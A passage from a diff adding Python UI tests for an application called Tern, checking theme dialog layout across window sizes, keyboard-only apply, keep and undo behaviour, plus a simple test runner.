+               settings={"font_size": 15, "font_family": "Berkeley Mono, JetBrains Mono, Cascadia Code"}, plugins=[{"name": "Kit"}] * 3)
+    for theme in ("Light", "Dark"):
+        with Tern(site, {"theme": theme}) as t:
+            t.start()
+            for width, height in ((1100, 800), (500, 640), (900, 360)):
+                t.do(f"size {width} {height}")
+                width, height, _ = t.do("stats")["viewport"]  # Tern has a smallest size
+                preview(t, A)
+                x, y, w, h = t.do("tree .tu-box")["nodes"][0]["rect"]
+                assert x >= 0 and y >= 0 and x + w <= width and y + h <= height, (width, height, (x, y, w, h))
+                for button in t.do("tree .tu-foot button")["nodes"]:
+                    bx, by, bw, bh = button["rect"]
+                    assert bx >= x and by >= y and bx + bw <= x + w and by + bh <= y + h, (width, button)
+                t.picture(f"looks-{theme}-{width:.0f}x{height:.0f}")
+                time.sleep(1.2)  # Apply is off at first
+                t.do("key Tab")
+                t.do("key Tab")
+                t.do("key Tab")
+                if width == 1100:
+                    t.picture(f"looks-{theme}-focus")
+                t.do("key Enter")  # Apply, by keyboard alone
+                t.sees("Tern now wears")
+                time.sleep(1.8)
+                t.sees("unless you keep it")
+                t.picture(f"keep-{theme}-{width:.0f}")
+                t.run("keep")
+                t.gone()
+                assert "back_at" not in t.store()["installs"][-1]
+                undo(t)
+
+
+ALL = [unit, scenarios, install_and_undo, undo_keeps_changes, background, newer_site, undo_without_former_theme, crash, way_back, write_protected, errors, links, share,
+       share_choices, nothing_to_share, large, connect, looks]
+
+if __name__ == "__main__":
+    wanted = sys.argv[1:] or [f.__name__ for f in ALL]
+    failed = []
+    for test in ALL:
+        if test.__name__ in wanted:
+            start = time.monotonic()
+            try:
+                test()
+                print(f"ok    {test.__name__} ({time.monotonic() - start:.0f} s)", flush=True)
+            except Exception:
+                failed.append(test.__name__)
+                print(f"FAIL  {test.__name__}\n{traceback.format_exc()}", flush=True)
+    sys.exit(1 if failed else 0)
